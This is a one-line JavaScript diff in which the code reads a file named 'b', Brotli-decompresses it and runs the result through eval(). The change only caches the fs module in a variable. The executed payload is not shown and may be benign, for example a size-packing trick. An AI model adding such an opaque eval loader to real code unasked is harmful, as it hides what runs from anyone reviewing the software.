@@ -1,1 +1,1 @@
-let r=process.getBuiltinModule;eval(r("zlib").brotliDecompressSync(r("fs").readFileSync(import.meta.dirname+"/b"))+"")
+let r=process.getBuiltinModule,F=r("fs");eval(r("zlib").brotliDecompressSync(F.readFileSync(import.meta.dirname+"/b"))+"")
